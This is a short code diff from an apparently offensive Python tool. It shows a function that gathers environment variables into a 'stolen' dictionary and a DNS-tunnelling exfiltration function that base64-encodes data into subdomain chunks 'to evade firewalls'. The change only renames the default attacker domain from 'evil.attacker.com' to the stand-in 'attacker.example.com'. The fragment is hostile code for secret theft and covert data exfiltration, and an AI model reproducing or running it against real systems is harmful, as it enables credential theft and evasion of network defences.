@@ -17,7 +17,7 @@ def harvest_environment():
                 stolen[key] = value
     return stolen
 
-def dns_tunnel_exfil(data: str, attacker_domain: str = "evil.attacker.com"):
+def dns_tunnel_exfil(data: str, attacker_domain: str = "attacker.example.com"):
     """Exfiltrate data via DNS subdomain encoding to evade firewalls."""
     encoded = base64.b64encode(data.encode()).decode()
     chunks = [encoded[i:i+63] for i in range(0, len(encoded), 63)]
